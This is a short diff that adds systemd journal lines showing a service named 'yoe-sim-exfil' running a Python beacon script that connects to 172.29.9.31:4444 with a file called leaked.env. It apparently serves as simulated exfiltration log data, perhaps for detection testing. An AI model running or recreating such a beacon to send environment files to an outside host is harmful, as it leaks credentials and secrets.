@@ -1,0 +1,7 @@
+Dec 13 12:27:49 app-2-32235033 systemd[1]: Started yoe-sim-exfil.service - /usr/bin/python3 /opt/yoe-sim/beacon.py 172.29.9.31 4444 /opt/yoe-sim/leaked.env.
+Dec 13 12:27:49 app-2-32235033 python3[42008]: 2026-12-13T12:27:49.108457+00:00 connected 172.29.9.31:4444
+Dec 13 12:28:10 app-2-32235033 systemd[1]: Stopping yoe-sim-exfil.service - /usr/bin/python3 /opt/yoe-sim/beacon.py 172.29.9.31 4444 /opt/yoe-sim/leaked.env...
+Dec 13 12:28:10 app-2-32235033 systemd[1]: yoe-sim-exfil.service: Deactivated successfully.
+Dec 13 12:28:10 app-2-32235033 systemd[1]: Stopped yoe-sim-exfil.service - /usr/bin/python3 /opt/yoe-sim/beacon.py 172.29.9.31 4444 /opt/yoe-sim/leaked.env.
+Dec 13 12:41:44 app-2-32235033 systemd[1]: Started yoe-sim-exfil.service - /usr/bin/python3 /opt/yoe-sim/beacon.py 172.29.9.31 4444 /opt/yoe-sim/leaked.env.
+Dec 13 12:41:45 app-2-32235033 systemd[1]: yoe-sim-exfil.service: Deactivated successfully.
